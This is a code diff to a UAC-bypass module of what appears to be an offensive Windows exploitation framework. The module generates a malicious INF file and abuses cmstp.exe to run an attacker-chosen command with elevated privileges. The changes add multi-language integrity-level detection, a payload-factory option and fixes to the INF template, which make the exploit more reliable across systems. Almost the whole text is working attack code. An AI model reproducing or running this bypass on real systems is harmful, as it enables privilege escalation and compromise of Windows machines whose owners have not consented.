@@ -53,6 +53,32 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
+
+# Payload factory integration: factory-generated INF can be used as an
+# alternative to the hardcoded _INF_TEMPLATE below.  The factory template
+# is functionally equivalent but maintained centrally in the payload engine.
+from winxploit.payload.templates.script_templates import generate_inf_payload
+
+# Multi-locale integrity level patterns for whoami /groups output
+_HIGH_INTEGRITY = (
+    "high mandatory level",
+    "hohe verbindlichkeitsstufe",
+    "niveau obligatoire élevé",
+    "nivel obligatorio alto",
+)
+_MEDIUM_INTEGRITY = (
+    "medium mandatory level",
+    "mittlere verbindlichkeitsstufe",
+    "niveau obligatoire moyen",
+    "nivel obligatorio medio",
+)
+_SYSTEM_INTEGRITY = (
+    "system mandatory level",
+    "systemverbindlichkeitsstufe",
+    "niveau obligatoire système",
+    "nivel obligatorio del sistema",
+)
 
 # ---------------------------------------------------------------------------
 # INF template
@@ -67,12 +93,7 @@ AdvancedINF=2.5
 UnRegisterOCXs=UnRegisterOCXSection
 
 [UnRegisterOCXSection]
-%11%\\scrobj.dll,NI,{{0}}
-
-[Strings]
-AppAct = "SOFTWARE\\Microsoft\\Connection Manager"
-ServiceName="WinxploitCMSTP"
-ShortSvcName="WinxploitCMSTP"
+%11%\\scrobj.dll,NI,{{B54F3741-5B07-11CF-A4B0-00AA004A55E8}}
 
 [DefaultInstall]
 CustomDestination=CustInstDestSectionAllUsers
@@ -89,6 +110,7 @@ taskkill /IM cmstp.exe /F
 "HKLM", "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\CMMGR32.EXE", "ProfileInstallPath", "%UnexpectedError%", ""
 
 [Strings]
+AppAct = "SOFTWARE\\Microsoft\\Connection Manager"
 ServiceName="WinxploitCMSTP"
 ShortSvcName="WinxploitCMSTP"
 """
@@ -147,6 +169,17 @@ class CMSTPBypass(BaseModule):
             required=True,
             default="cmd.exe /c whoami > C:\\Windows\\Temp\\uac_bypass.txt",
         )
+        self.register_option(
+            name="USE_PAYLOAD_FACTORY",
+            description=(
+                "Use the payload factory's generate_inf_payload() instead of "
+                "the hardcoded INF template.  The factory template is centrally "
+                "maintained and may include updates not yet in this module."
+            ),
+            option_type=OptionType.BOOLEAN,
+            required=False,
+            default=False,
+        )
 
     # ======================================================================
     # Lifecycle
@@ -188,7 +221,7 @@ class CMSTPBypass(BaseModule):
         output_lines.append("=" * 70)
         output_lines.append("")
 
-        command = self.get_option("COMMAND")
+        command = sanitize_command_arg(self.get_option("COMMAND"))
 
         try:
             # Pre-flight
@@ -209,7 +242,16 @@ class CMSTPBypass(BaseModule):
             output_lines.append(f"[*] Generating malicious INF file: {inf_path}")
             output_lines.append(f"[*] Payload: {command}")
 
-            inf_content = _INF_TEMPLATE.format(command=command)
+            # Use payload factory INF generator if requested; otherwise use
+            # the hardcoded _INF_TEMPLATE that ships with this module.
+            use_factory = self.get_option("USE_PAYLOAD_FACTORY")
+            if use_factory:
+                output_lines.append(
+                    "[*] Using payload factory generate_inf_payload()"
+                )
+                inf_content = generate_inf_payload(command)
+            else:
+                inf_content = _INF_TEMPLATE.format(command=command)
 
             # Write INF file via cmd echo (handles multi-line)
             # Use PowerShell for reliable multi-line write
@@ -331,12 +373,12 @@ class CMSTPBypass(BaseModule):
             return False, "Current user is not in the local Administrators group"
 
         lower = stdout.lower()
-        if "high mandatory level" in lower:
+        if any(kw in lower for kw in _HIGH_INTEGRITY):
             return False, "Already running with High integrity"
-        if "system mandatory level" in lower:
+        if any(kw in lower for kw in _SYSTEM_INTEGRITY):
             return False, "Already running as SYSTEM"
 
-        integrity = "Medium" if "medium mandatory level" in lower else "Unknown"
+        integrity = "Medium" if any(kw in lower for kw in _MEDIUM_INTEGRITY) else "Unknown"
 
         stdout, _, rc = await self._exec(
             session,
